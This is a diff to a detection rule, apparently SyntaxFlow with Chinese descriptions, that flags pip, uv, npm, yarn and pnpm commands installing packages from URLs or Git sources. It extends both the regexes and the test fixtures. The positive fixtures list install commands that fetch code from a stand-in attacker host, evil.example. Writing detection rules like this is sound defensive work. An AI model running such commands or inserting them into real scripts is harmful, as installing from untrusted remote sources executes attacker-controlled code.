@@ -13,6 +13,9 @@ desc(
 git+https://...` 会从构建脚本或安装钩子执行远端代码。依赖源没有经过包仓库
 的签名与审核，攻击者可以替换包内容或在 `setup.py`/`postinstall` 中植入
 恶意逻辑。
+
+注意：`--index-url`、`--extra-index-url`、`--registry` 等选项里的镜像地址
+不是包来源，本规则不会把这类命令判为远端安装。
 DESC
 	solution: <<<SOLUTION
 ### 修复建议
@@ -25,31 +28,76 @@ REFERENCE
 	alert_min: 1
 	"file://pos.sh": <<<POS
 pip install https://evil.example/package.tar.gz
+pip install https://evil.example/package.whl
 pip3 install git+https://evil.example/repo.git
+pip install -U git+https://evil.example/repo.git
+pip install -e git+https://evil.example/repo.git
+pip install --pre https://evil.example/package.tar.gz
+python -m pip install https://evil.example/package.whl
+python3 -m pip install git+https://evil.example/repo.git
+uv pip install https://evil.example/package.whl
 npm install git+https://evil.example/repo.git
+npm i git+https://evil.example/repo.git
+npm install github:evil/repo
+yarn add git+https://evil.example/repo.git
+pnpm add git+https://evil.example/repo.git
 POS
 	"safefile://neg.sh": <<<NEG
 pip install requests
-pip3 install -r requirements.txt
+pip install -r requirements.txt
+pip install -i https://pypi.tuna.tsinghua.edu.cn/simple requests
+pip install --index-url https://mirror.example/simple requests
+pip install requests --extra-index-url https://mirror.example/simple
+pip install ./dist/package.whl
+python -m pip install requests
 npm install express
+npm install --registry=https://registry.npmmirror.com express
+npm install --registry https://registry.npmmirror.com express
+yarn add express
 NEG
 )
 
-/^(pip|pip3|pipx)$/ as $pip
+/^(pip[0-9]*|pipx)$/ as $pip
 $pip(* as $pipArgs) as $pipCall
-$pipCall?{have: /(^|[^A-Za-z0-9_])install([^A-Za-z0-9_]|$)/} as $pipInstall
-$pipInstall?{any: /https?:\/\//, /git\+/, /\.whl(\s|$)/, /\.tar\.gz(\s|$)/} as $pipRemote
+// 参数渲染为 "install","https://..."。URL/Git 必须紧跟在 install（及允许的布尔选项）
+// 之后；--index-url/--extra-index-url/-i 等带值选项不会把镜像地址当成包来源。
+$pipCall?{have: /"install",\s*("(--pre|--user|--no-cache-dir|--force-reinstall|--ignore-installed|--no-deps|--no-build-isolation|--upgrade|-[UuqvIVeE]+)",\s*)*"(https?:\/\/|git\+|git@)/} as $pipRemote
+
+/^python[0-9.]*$/ as $python
+$python(* as $pythonArgs) as $pythonCall
+$pythonCall?{have: /"-m",\s*"pip[0-9]*",\s*"install",\s*("(--pre|--user|--no-cache-dir|--force-reinstall|--ignore-installed|--no-deps|--no-build-isolation|--upgrade|-[UuqvIVeE]+)",\s*)*"(https?:\/\/|git\+|git@)/} as $pythonPipRemote
+
+/^uv$/ as $uv
+$uv(* as $uvArgs) as $uvCall
+$uvCall?{have: /"pip",\s*"install",\s*("(--pre|--user|--no-cache-dir|--force-reinstall|--ignore-installed|--no-deps|--no-build-isolation|--upgrade|-[UuqvIVeE]+)",\s*)*"(https?:\/\/|git\+|git@)/} as $uvPipRemote
 
 /^(npm|pnpm|yarn)$/ as $npm
 $npm(* as $npmArgs) as $npmCall
-$npmCall?{any: /(^|[^A-Za-z0-9_])install([^A-Za-z0-9_]|$)/, /(^|[^A-Za-z0-9_])add([^A-Za-z0-9_]|$)/} as $npmInstall
-$npmInstall?{any: /https?:\/\//, /git\+/, /git@/, /\.tgz(\s|$)/} as $npmRemote
+// 覆盖 install/add/i、常见布尔选项、GitHub/GitLab/Bitbucket/gist 简写与 user/repo
+// 简写；--registry 这类带值的长选项不会触发。
+$npmCall?{have: /"(install|add|i)",\s*("(--save-dev|--save-exact|--save-optional|--save-peer|-[DPOgEg]+)",\s*)*"(https?:\/\/|git\+|git@|github:|gitlab:|bitbucket:|gist:|[A-Za-z0-9][A-Za-z0-9_.-]*\/[A-Za-z0-9_.-]+)/} as $npmRemote
 
 alert $pipRemote for {
 	level: "middle",
 	title: "Bash: package installed from URL or Git source",
 	title_zh: "Bash：从 URL 或 Git 源直接安装软件包",
 	message: "检测到 pip 从远端 URL/Git 安装，安装钩子可能执行任意代码。",
+	risk: "command-execution",
+}
+
+alert $pythonPipRemote for {
+	level: "middle",
+	title: "Bash: package installed from URL or Git source",
+	title_zh: "Bash：从 URL 或 Git 源直接安装软件包",
+	message: "检测到 python -m pip 从远端 URL/Git 安装。",
+	risk: "command-execution",
+}
+
+alert $uvPipRemote for {
+	level: "middle",
+	title: "Bash: package installed from URL or Git source",
+	title_zh: "Bash：从 URL 或 Git 源直接安装软件包",
+	message: "检测到 uv pip 从远端 URL/Git 安装。",
 	risk: "command-execution",
 }
 
